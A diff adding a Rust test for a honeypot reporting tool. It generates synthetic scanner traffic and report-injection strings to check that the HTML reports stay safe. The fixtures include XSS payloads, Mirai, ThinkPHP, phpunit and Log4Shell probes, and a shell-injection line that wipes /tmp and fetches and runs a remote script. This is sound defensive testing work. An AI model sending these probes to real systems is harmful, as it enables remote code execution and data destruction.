@@ -1,0 +1,416 @@
+//! The report corpus (spec 18 §5–6): synthetic traffic, like what a honeypot sees plus strings
+//! aimed at the report itself, recorded into a data folder, run, and reported. The browser tests
+//! open what it writes. Addresses are from the documentation ranges (RFC 5737, RFC 3849).
+//!
+//! `cargo xtask ui` runs it with `DRIVEBY_REPORT_FIXTURES` set to a scratch folder:
+//! `cargo test -p driveby --bin driveby report_corpus -- --ignored`.
+
+#![allow(clippy::unwrap_used, reason = "test code")]
+
+use std::path::Path;
+
+use driveby_record::event::{Bytes, Close, Conn, ConnId, Dgram, Mode};
+use driveby_record::{Event, JsonlWriter, Micros, SegmentLength, Source, now_micros};
+
+use crate::feeds::testdb;
+
+const MIN: Micros = 60_000_000;
+const HOUR: Micros = 60 * MIN;
+
+/// What the corpus tries to run: the browser tests define it and fail if it is ever called.
+const CANARY: &str = "__drivebyCanary()";
+
+/// Strings aimed at the report: markup, script, template, and chart-label injection, terminal
+/// escapes, bidirectional overrides, and the separators JavaScript treats as line ends.
+fn hostile() -> Vec<String> {
+    let c = CANARY;
+    let mut all = vec![
+        format!("</script><script>{c}</script>"),
+        format!("<img src=x onerror={c}>"),
+        format!("<svg/onload={c}>"),
+        format!("javascript:{c}"),
+        format!("\"><iframe srcdoc=\"<script>parent.{c}</script>\">"),
+        format!("{{{{constructor.constructor('{c}')()}}}}"),
+        format!("{{@html '<img src=x onerror={c}>'}}"),
+        format!("{{a|rich}}{{b|text}} ${{{c}}}"),
+        format!("<!--<script>{c}</script>-->"),
+    ];
+    all.extend(
+        [
+            "\u{1b}[2J\u{1b}[31mred\u{1b}[0m\u{7}",
+            "\u{202e}gnp.exe\u{202c} \u{2066}isolate\u{2069}",
+            "line\u{2028}separator\u{2029}paragraph",
+            "<style>*{display:none}</style><link rel=stylesheet href=https://192.0.2.1/x.css>",
+            "<meta http-equiv=refresh content=\"0;url=https://192.0.2.1/\">",
+            "<a href=\"https://192.0.2.1/\">click</a>",
+        ]
+        .map(str::to_owned),
+    );
+    all
+}
+
+fn conn(n: u64, src: &str, port: u16, at: Micros, payload: &[u8]) -> Event {
+    Event::Conn(Conn {
+        v: 1,
+        ts: at + 1_000_000,
+        seq: 0,
+        id: ConnId([u8::try_from(n % 251).unwrap(); 16]),
+        start: at,
+        end: at + 1_000_000,
+        src: src.parse().unwrap(),
+        sport: 40000 + u16::try_from(n % 20_000).unwrap(),
+        dst: "198.51.100.2".parse().unwrap(),
+        dport: port,
+        orig_dport: None,
+        mode: Mode::Banner,
+        preset: None,
+        tls: None,
+        rx: Bytes(payload.to_vec()),
+        rx_len: payload.len() as u64,
+        rx_truncated: false,
+        rx_omitted: None,
+        chunks: Vec::new(),
+        tx_len: 0,
+        replies: 0,
+        greeted: false,
+        close: if payload.is_empty() {
+            Close::PeerReset
+        } else {
+            Close::PeerClosed
+        },
+    })
+}
+
+fn dgram(src: &str, port: u16, at: Micros, data: &[u8]) -> Event {
+    Event::Dgram(Dgram {
+        v: 1,
+        ts: at,
+        seq: 0,
+        src: src.parse().unwrap(),
+        sport: 53_000,
+        dst: "198.51.100.2".parse().unwrap(),
+        dport: port,
+        data: Bytes(data.to_vec()),
+        len: data.len() as u64,
+        truncated: false,
+        omitted: None,
+    })
+}
+
+fn http(path: &str, headers: &[(&str, &str)]) -> Vec<u8> {
+    let mut out = format!("GET {path} HTTP/1.1\r\n").into_bytes();
+    for (name, value) in headers {
+        out.extend_from_slice(format!("{name}: {value}\r\n").as_bytes());
+    }
+    out.extend_from_slice(b"\r\n");
+    out
+}
+
+/// The corpus's records, one every few minutes over `hours` hours before `end`.
+#[expect(
+    clippy::too_many_lines,
+    reason = "one list of the corpus's traffic, kind by kind"
+)]
+fn records(end: Micros, hours: u64) -> Vec<Event> {
+    let mut out = Vec::new();
+    let start = end - hours * HOUR;
+    let hostile = hostile();
+    let mut n = 0u64;
+    let mut t = start;
+    while t < end {
+        let i = n;
+        n += 1;
+        let pick = |list: &[&str]| list[usize::try_from(i).unwrap() % list.len()].to_owned();
+        let at = t;
+        // Busier by day, and a burst of scans in the last hours.
+        t += if (t / HOUR) % 24 < 8 {
+            7 * MIN
+        } else {
+            3 * MIN
+        };
+        match i % 13 {
+            0 => {
+                // Research scanners sweeping ports with SYNs that complete and close.
+                let src = pick(&["192.0.2.10", "192.0.2.11", "192.0.2.12"]);
+                for k in 0..4u16 {
+                    let port = [21, 22, 23, 80, 443, 445, 3389, 5900, 8080, 8443]
+                        [usize::from((u16::try_from(i % 10).unwrap() + k) % 10)];
+                    out.push(conn(n * 10 + u64::from(k), &src, port, at, b""));
+                }
+            }
+            1 | 2 => {
+                let src = pick(&["192.0.2.130", "192.0.2.131", "192.0.2.132", "2001:db8::7"]);
+                out.push(conn(n, &src, 22, at, b"SSH-2.0-libssh_0.9.6\r\n"));
+            }
+            3 => {
+                let src = pick(&["192.0.2.200", "192.0.2.201", "192.0.2.202"]);
+                out.push(conn(
+                    n,
+                    &src,
+                    23,
+                    at,
+                    b"root\r\nxc3511\r\nenable\r\nsystem\r\nshell\r\nsh\r\n/bin/busybox MIRAI\r\n",
+                ));
+            }
+            4 => {
+                let src = pick(&["192.0.2.70", "192.0.2.71"]);
+                let payload = pick(&[
+                    "GET /index.php?s=/Index/\\think\\app/invokefunction&function=call_user_func_array&vars[0]=md5&vars[1][]=HelloThinkPHP21 HTTP/1.1\r\nHost: 198.51.100.2\r\nUser-Agent: Mozilla/5.0\r\n\r\n",
+                    "POST /vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php HTTP/1.1\r\nHost: 198.51.100.2\r\nContent-Length: 24\r\n\r\n<?php echo(md5(\"hi\"));?>",
+                    "GET /shell?cd+/tmp;rm+-rf+*;wget+http://203.0.113.66/bins/x.sh;chmod+777+x.sh;sh+x.sh HTTP/1.1\r\nHost: 198.51.100.2\r\nUser-Agent: Hello, world\r\n\r\n",
+                    "GET / HTTP/1.1\r\nHost: 198.51.100.2\r\nUser-Agent: ${jndi:ldap://203.0.113.77:1389/Exploit}\r\n\r\n",
+                ]);
+                out.push(conn(n, &src, 80, at, payload.as_bytes()));
+            }
+            5 | 6 => {
+                let src = pick(&[
+                    "198.51.100.5",
+                    "198.51.100.6",
+                    "198.51.100.7",
+                    "198.51.100.200",
+                ]);
+                let path = pick(&[
+                    "/.env",
+                    "/wp-login.php",
+                    "/.git/config",
+                    "/admin/config.php",
+                    "/actuator/env",
+                ]);
+                let payload = http(
+                    &path,
+                    &[
+                        ("Host", "198.51.100.2"),
+                        ("User-Agent", "Mozilla/5.0 (X11; Linux x86_64) zgrab/0.x"),
+                    ],
+                );
+                out.push(conn(n, &src, 8080, at, &payload));
+            }
+            7 => {
+                // Everything aimed at the report, in every field a request has.
+                let h = &hostile[usize::try_from(i / 13).unwrap() % hostile.len()];
+                let mut payload = http(
+                    &format!("/{h}"),
+                    &[
+                        ("Host", h),
+                        ("User-Agent", h),
+                        ("Referer", "javascript:__drivebyCanary()"),
+                        ("X-Forwarded-For", h),
+                        ("Cookie", "session=</script>"),
+                    ],
+                );
+                // And bytes that aren't UTF-8.
+                payload.extend_from_slice(b"\xff\xfe\xc0\xaf<script>__drivebyCanary()</script>");
+                out.push(conn(n, "198.51.100.9", 80, at, &payload));
+            }
+            8 => {
+                let (src, data): (&str, &[u8]) = match i % 3 {
+                    0 => ("198.51.100.130", b"\x12\x34\x01\x00\x00\x01\x00\x00\x00\x00\x00\x01\x03isc\x03org\x00\x00\xff\x00\x01"),
+                    1 => ("198.51.100.131", b"\x17\x00\x03\x2a\x00\x00\x00\x00"),
+                    _ => ("198.51.100.132", b"\x00\x01\x00\x00\x00\x01\x00\x00stats\r\n"),
+                };
+                let port = match i % 3 {
+                    0 => 53,
+                    1 => 123,
+                    _ => 11211,
+                };
+                out.push(dgram(src, port, at, data));
+            }
+            9 => {
+                let (src, agent) = if i.is_multiple_of(2) {
+                    (
+                        "203.0.113.5",
+                        "Mozilla/5.0 (compatible; Googlebot/2.1; +http://www.google.com/bot.html)",
+                    )
+                } else {
+                    (
+                        "203.0.113.140",
+                        "Mozilla/5.0 (compatible; Googlebot/2.1; +http://www.google.com/bot.html)",
+                    )
+                };
+                let payload = http(
+                    "/robots.txt",
+                    &[("Host", "honeypot.example"), ("User-Agent", agent)],
+                );
+                out.push(conn(n, src, 80, at, &payload));
+            }
+            10 => {
+                let payload = http(
+                    "/",
+                    &[
+                        ("Host", "198.51.100.2"),
+                        (
+                            "User-Agent",
+                            "Mozilla/5.0 (compatible; GPTBot/1.2; +https://openai.com/gptbot)",
+                        ),
+                    ],
+                );
+                out.push(conn(n, "203.0.113.141", 443, at, &payload));
+            }
+            11 => {
+                // Bytes nothing recognizes.
+                let data: Vec<u8> = (0..64u8)
+                    .map(|b| {
+                        b.wrapping_mul(37)
+                            .wrapping_add(u8::try_from(i % 200).unwrap())
+                    })
+                    .collect();
+                out.push(conn(n, "203.0.113.20", 4444, at, &data));
+            }
+            _ => {
+                let h = &hostile[usize::try_from(i / 13).unwrap() % hostile.len()];
+                let mut payload = format!("SSH-2.0-{h}\r\n").into_bytes();
+                payload.truncate(250);
+                out.push(conn(n, "192.0.2.210", 2222, at, &payload));
+            }
+        }
+    }
+    out
+}
+
+fn install(data: &Path, feed: &str, bytes: &[u8]) {
+    let folder = data.join("feeds").join(feed).join("20261201T000000Z");
+    std::fs::create_dir_all(&folder).unwrap();
+    std::fs::write(folder.join("data"), bytes).unwrap();
+    std::fs::write(folder.join("meta.json"), "{}").unwrap();
+}
+
+fn feeds(data: &Path) {
+    let [script, img, ..] = &hostile()[..] else {
+        unreachable!()
+    };
+    let city = testdb::build(
+        "DBIP-City-Lite",
+        &[
+            (
+                "192.0.2.0/26",
+                testdb::city("US", "Virginia", "Ashburn", 39.04, -77.49),
+            ),
+            (
+                "192.0.2.64/26",
+                testdb::city("CN", "Beijing", "Beijing", 39.9, 116.4),
+            ),
+            (
+                "192.0.2.128/26",
+                testdb::city("NL", "North Holland", "Amsterdam", 52.37, 4.89),
+            ),
+            (
+                "192.0.2.192/26",
+                testdb::city("BR", "São Paulo", img, -23.55, -46.63),
+            ),
+            (
+                "198.51.100.0/25",
+                testdb::city("DE", "Hesse", "Frankfurt", 50.11, 8.68),
+            ),
+            (
+                "198.51.100.128/25",
+                testdb::city("RU", "Moscow", "Moscow", 55.75, 37.62),
+            ),
+            (
+                "203.0.113.0/25",
+                testdb::city("US", "California", "Mountain View", 37.39, -122.08),
+            ),
+            (
+                "203.0.113.128/25",
+                testdb::city("JP", "Tokyo", "Tokyo", 35.68, 139.69),
+            ),
+            (
+                "2001:db8::/32",
+                testdb::city("GB", "England", "London", 51.5, -0.12),
+            ),
+        ],
+    );
+    let asn = testdb::build(
+        "DBIP-ASN-Lite",
+        &[
+            ("192.0.2.0/26", testdb::asn(64500, "Example Scanning Inc.")),
+            ("192.0.2.64/26", testdb::asn(64501, script)),
+            ("192.0.2.128/26", testdb::asn(64502, "Example Cloud B.V.")),
+            (
+                "192.0.2.192/26",
+                testdb::asn(64503, "Residencial \u{202e}evil\u{202c} Ltda"),
+            ),
+            (
+                "198.51.100.0/25",
+                testdb::asn(64504, "Example Hosting GmbH"),
+            ),
+            ("198.51.100.128/25", testdb::asn(64505, "Example Telecom")),
+            ("203.0.113.0/25", testdb::asn(64506, "Example Search LLC")),
+            (
+                "203.0.113.128/25",
+                testdb::asn(64507, "Example Broadband K.K."),
+            ),
+            ("2001:db8::/32", testdb::asn(64508, "Example IPv6 Ltd")),
+        ],
+    );
+    install(data, "dbip-city", &city);
+    install(data, "dbip-asn", &asn);
+    install(
+        data,
+        "scanners",
+        b"192.0.2.10/31 censys\n192.0.2.12/32 shodan\n",
+    );
+    install(data, "tor-exits", b"198.51.100.200\n");
+    install(data, "firehol-level1", b"192.0.2.70/31\n192.0.2.200/30\n");
+    install(
+        data,
+        "googlebot",
+        br#"{"creationTime":"2026-12-01T00:00:00","prefixes":[{"ipv4Prefix":"203.0.113.0/29"}]}"#,
+    );
+}
+
+fn config(dir: &Path) -> driveby_config::Config {
+    let text = format!(
+        "[sensor]\nid = \"corpus\"\n[storage]\ndata_dir = \"{}\"\n[reports]\ndir = \"{}\"\n",
+        dir.join("data").display(),
+        dir.join("reports").display()
+    );
+    driveby_config::parse(text.as_bytes()).unwrap().config
+}
+
+/// Builds the corpus's reports in `$DRIVEBY_REPORT_FIXTURES`: `reports/custom/*.html` with the
+/// UI beside them, `reports/standalone.html`, and `reports/cut.html` (a tiny size budget).
+#[test]
+#[ignore = "run by cargo xtask ui, for the browser tests"]
+fn report_corpus() {
+    fn last(standalone: bool, out: Option<&Path>) -> super::Options<'_> {
+        super::Options {
+            request: crate::period::Request {
+                last: Some("24h"),
+                ..crate::period::Request::default()
+            },
+            standalone,
+            out,
+        }
+    }
+    let Some(dir) = std::env::var_os("DRIVEBY_REPORT_FIXTURES").map(std::path::PathBuf::from)
+    else {
+        return;
+    };
+    let _ = std::fs::remove_dir_all(&dir);
+    let raw = dir.join("data/raw/corpus");
+    std::fs::create_dir_all(&raw).unwrap();
+    feeds(&dir.join("data"));
+    let now = now_micros();
+    let end = now - now % HOUR - HOUR;
+    let mut writer = JsonlWriter::new(raw.clone(), Source::Listen, SegmentLength::M5);
+    for mut event in records(end, 20) {
+        let at = crate::summary::Builder::time_of(&event).max(event.ts());
+        writer.write(&mut event, at).unwrap();
+    }
+    writer.close().unwrap();
+    let mut config = config(&dir);
+    assert_eq!(
+        crate::pipeline::run(&config, false, false),
+        std::process::ExitCode::SUCCESS
+    );
+    let run = |config: &driveby_config::Config, options: &super::Options<'_>| {
+        assert_eq!(super::run(config, options), std::process::ExitCode::SUCCESS);
+    };
+    run(&config, &last(false, None));
+    run(
+        &config,
+        &last(true, Some(&dir.join("reports/standalone.html"))),
+    );
+    config.reports.max_data = driveby_config::units::Size(20_000);
+    run(&config, &last(false, Some(&dir.join("reports/cut.html"))));
+}
